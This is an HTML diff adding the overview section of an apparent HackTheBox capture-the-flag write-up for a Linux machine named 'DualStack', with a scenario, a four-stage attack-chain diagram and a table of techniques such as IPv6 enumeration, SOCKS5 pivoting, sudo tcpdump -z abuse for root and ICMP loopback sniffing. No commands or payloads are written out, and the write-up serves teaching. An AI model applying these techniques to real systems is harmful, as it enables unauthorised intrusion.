+    <h3 style="font-size:22px; margin-top:0">The Scenario</h3>
+    <p>DualStack is a Hard Linux machine built entirely around networking concepts and protocol-level thinking. The story follows a CyberCorp sysadmin who hardened the server using iptables but only restricted IPv4 traffic, completely forgetting that IPv6 was running in parallel on every service. Each stage requires the player to understand and abuse a different networking protocol — punishing those who rely on tooling without understanding what runs underneath.</p>
+
+    <div style="margin-top:36px">
+      <div class="section-label">Attack Chain</div>
+      <div class="flow-diagram">
+        <div class="flow-node s1"><div class="flow-node-label">Stage 1</div><div class="flow-node-title">SSH over IPv6</div></div>
+        <div class="flow-arrow">→</div>
+        <div class="flow-node s2"><div class="flow-node-label">Stage 2</div><div class="flow-node-title">SOCKS5 + RCE</div></div>
+        <div class="flow-arrow">→</div>
+        <div class="flow-node s3"><div class="flow-node-label">Stage 3</div><div class="flow-node-title">BGP / tcpdump</div></div>
+        <div class="flow-arrow">→</div>
+        <div class="flow-node s4"><div class="flow-node-label">Stage 4</div><div class="flow-node-title">ICMP Sniff</div></div>
+      </div>
+    </div>
+
+    <div style="margin-top:36px">
+      <div class="section-label">Techniques Summary</div>
+      <table>
+        <thead><tr><th>Stage</th><th>Protocol</th><th>Technique</th><th>User</th></tr></thead>
+        <tbody>
+          <tr><td>1</td><td>SSH / IPv6</td><td>Dual-stack enumeration, backup file analysis</td><td>netadmin</td></tr>
+          <tr><td>2</td><td>SOCKS5 / HTTP</td><td>Proxy pivoting, UID-owner bypass, internal API abuse</td><td>www-data</td></tr>
+          <tr><td>3</td><td>BGP / tcpdump</td><td>sudo -z flag abuse, 1-second file rotation trigger</td><td>root</td></tr>
+          <tr><td>4</td><td>ICMP</td><td>Loopback traffic capture, XOR decryption</td><td>root flag</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    </div>
+</div>
+
+<div class="footer">
+  <div class="container">DualStack — HackTheBox Machine Writeup &nbsp;|&nbsp; All techniques for educational purposes only</div>
+</div>
+
+</body>
+</html>
